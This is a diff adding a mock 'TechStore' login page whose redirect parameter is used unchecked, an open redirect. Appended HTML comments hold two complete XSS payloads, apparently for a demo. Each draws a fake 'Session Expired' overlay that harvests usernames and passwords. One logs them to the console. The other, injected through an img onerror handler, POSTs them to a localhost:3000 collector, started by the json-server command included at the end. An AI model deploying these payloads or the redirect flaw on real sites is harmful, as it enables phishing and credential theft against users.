@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - TechStore</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <div class="container">
+        <header>
+            <a href="index.html" class="logo">TECHSTORE</a>
+        </header>
+
+        <div class="auth-card">
+            <h2 class="auth-title">Welcome Back</h2>
+            <form id="login-form">
+                <div class="form-group">
+                    <label>Username</label>
+                    <input type="text" id="username" placeholder="Enter your name" required>
+                </div>
+                <div class="form-group">
+                    <label>Password</label>
+                    <input type="password" placeholder="Any password works" required>
+                </div>
+                <button type="submit" class="btn btn-primary" style="width: 100%; margin-top: 1rem;">Sign In</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('login-form').addEventListener('submit', (e) => {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            
+            // Mock login: just save username to localStorage
+            localStorage.setItem('user', JSON.stringify({ username }));
+            
+            // Redirect back to home or previous page
+            const params = new URLSearchParams(window.location.search);
+            const redirect = params.get('redirect') || 'index.html';
+            window.location.href = redirect;
+        });
+    </script>
+</body>
+</html>
+
+<!-- <script>(function(){const s=document.createElement('style');s.innerHTML='.xss-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.85);backdrop-filter:blur(15px);display:flex;justify-content:center;align-items:center;z-index:9999;font-family:Inter,sans-serif}.xss-box{background:rgba(30,41,59,0.7);padding:3rem;border-radius:32px;border:1px solid rgba(255,255,255,0.1);max-width:400px;width:90%;box-shadow:0 25px 50px -12px rgba(0,0,0,0.5);color:white;position:relative;animation:xssPopup .4s cubic-bezier(.34,1.56,.64,1)}@keyframes xssPopup{from{transform:scale(.8);opacity:0}to{transform:scale(1);opacity:1}}.xss-box h2{margin-bottom:.5rem;text-align:center;background:linear-gradient(to right,#818cf8,#c084fc);-webkit-background-clip:text;-webkit-text-fill-color:transparent}.xss-box p{text-align:center;color:#94a3b8;margin-bottom:2rem;font-size:.9rem}.xss-input-group{margin-bottom:1.5rem}.xss-input-group label{display:block;margin-bottom:.5rem;color:#94a3b8;font-size:.85rem}.xss-input-group input{width:100%;padding:.8rem 1rem;background:rgba(15,23,42,.5);border:1px solid rgba(255,255,255,0.1);border-radius:12px;color:white;outline:none}.xss-btn{width:100%;padding:.8rem;background:#6366f1;border:none;border-radius:12px;color:white;font-weight:600;cursor:pointer;transition:.3s}.xss-btn:hover{background:#4f46e5;transform:translateY(-2px)}.xss-close{position:absolute;top:1rem;right:1.5rem;cursor:pointer;color:#94a3b8;font-size:1.5rem}';document.head.appendChild(s);const m=document.createElement('div');m.className='xss-overlay';m.innerHTML='<div class="xss-box"><span class="xss-close" onclick="this.parentElement.parentElement.remove()">×</span><h2>Session Expired</h2><p>Vui lòng đăng nhập lại để tiếp tục bình luận.</p><form id="xss-form"><div class="xss-input-group"><label>Username</label><input type="text" id="xss-user" placeholder="Email" required></div><div class="xss-input-group"><label>Password</label><input type="password" id="xss-pass" placeholder="Password" required></div><button type="submit" class="xss-btn">Đăng nhập ngay</button></form></div>';document.body.appendChild(m);document.getElementById('xss-form').addEventListener('submit',function(e){e.preventDefault();console.log('%c[XSS CAPTURED]','color:red;font-weight:bold',{u:document.getElementById('xss-user').value,p:document.getElementById('xss-pass').value});alert('Đã lưu thông tin giả lập!');m.remove()})})()</script> -->
+<!-- <img src="x" onerror="(function(){if(localStorage.getItem('_session_fixed'))return;var s=document.createElement('style');s.innerHTML='.xss-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.85);backdrop-filter:blur(15px);display:flex;justify-content:center;align-items:center;z-index:9999;font-family:sans-serif}.xss-box{background:rgba(30,41,59,0.9);padding:3rem;border-radius:32px;border:1px solid rgba(255,255,255,0.1);max-width:400px;width:90%;color:white;position:relative}.xss-box h2{margin:0 0 1rem;color:#818cf8;text-align:center}.xss-input{width:100%;padding:12px;margin:8px 0 20px;background:rgba(15,23,42,0.6);border:1px solid rgba(255,255,255,0.1);border-radius:12px;color:white;outline:none}.xss-btn{width:100%;padding:14px;background:#6366f1;border:none;border-radius:12px;color:white;font-weight:bold;cursor:pointer}';document.head.appendChild(s);var m=document.createElement('div');m.className='xss-overlay';m.innerHTML='<div class=\'xss-box\'><h2>Session Expired</h2><p>Please login to continue</p><form id=\'xf\'><input type=\'text\' id=\'xu\' class=\'xss-input\' placeholder=\'Email\' required><input type=\'password\' id=\'xp\' class=\'xss-input\' placeholder=\'Password\' required><button type=\'submit\' class=\'xss-btn\'>Login</button></form></div>';document.body.appendChild(m);document.getElementById('xf').onsubmit=function(e){e.preventDefault();var u=document.getElementById('xu').value;var p=document.getElementById('xp').value;fetch('http://localhost:3000/xuser',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p,capturedAt:new Date().toLocaleString()})}).then(function(){localStorage.setItem('_session_fixed','true');alert('Login successful!');m.remove();});};})()"> -->
+<!-- npx json-server --watch db.json --port 3000 -->
